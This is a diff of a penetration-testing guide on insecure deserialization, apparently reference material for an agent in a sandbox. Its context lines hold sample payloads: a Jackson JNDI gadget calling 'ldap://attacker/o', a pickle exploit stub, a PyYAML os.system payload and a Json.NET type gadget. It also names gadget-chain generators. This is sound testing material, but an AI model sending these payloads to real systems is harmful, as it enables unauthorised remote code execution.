@@ -37,6 +37,7 @@ Insecure deserialization passes attacker-controlled byte streams or structured b
 - Framework indicators: Java apps with Spring, Struts, JSF; PHP with Symfony sessions
 
 **White-Box Indicators**
+
 ```
 pickle.loads    unserialize(    ObjectInputStream    BinaryFormatter
 yaml.load       readObject(     TypeNameHandling    Marshal.load
@@ -58,14 +59,17 @@ yaml.load       readObject(     TypeNameHandling    Marshal.load
 3. Generate gadget payload for available chain; expect DNS/HTTP callback or command execution
 
 **Jackson / JSON Typing**
+
 ```json
 ["com.sun.rowset.JdbcRowSetImpl", {"dataSourceName":"ldap://attacker/o", "autoCommit":true}]
 ```
+
 When `enableDefaultTyping` or `@JsonTypeInfo` allows attacker-chosen types.
 
 ### Python Pickle
 
 Pickle executes arbitrary code during unpickling by design:
+
 ```python
 import pickle, os, base64
 class Exploit:
@@ -75,9 +79,11 @@ class Exploit:
 ```
 
 **YAML**
+
 ```yaml
 !!python/object/apply:os.system ['id']
 ```
+
 When `yaml.load` used instead of `yaml.safe_load`.
 
 ### PHP unserialize()
@@ -98,9 +104,11 @@ When `yaml.load` used instead of `yaml.safe_load`.
 - Never safe on untrusted input; full RCE with known gadget chains (ysoserial.net)
 
 **Json.NET**
+
 ```json
 {"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework", ...}
 ```
+
 When `TypeNameHandling` != `None`.
 
 **ViewState**
@@ -180,7 +188,7 @@ When `TypeNameHandling` != `None`.
 Payload generation is the practitioner's core tool here. The sandbox has `git`/`python`/`go` and **interactsh-client** (OAST); add a JRE or `php-cli` if you need the Java/PHP generators.
 
 | Tool | Language / format | Use |
-| ------|-------------------|-----|
+| ------ | ------------------- | ----- |
 | **ysoserial** (frohoff) | Java native | Gadget-chain payloads: `CommonsCollections1-7`, `Groovy1`, `Spring1/2`, and `URLDNS` for a safe no-exec DNS oracle. Needs a JRE. |
 | **phpggc** (ambionics) | PHP `unserialize` / Phar | Framework POP chains (Laravel, Symfony, WordPress, Drupal, Monolog). Needs `php-cli`. |
 | **ysoserial.net** | .NET `BinaryFormatter` / Json.NET | Windows/.NET gadget payloads. Needs .NET/mono — usually out of scope in a Linux sandbox. |
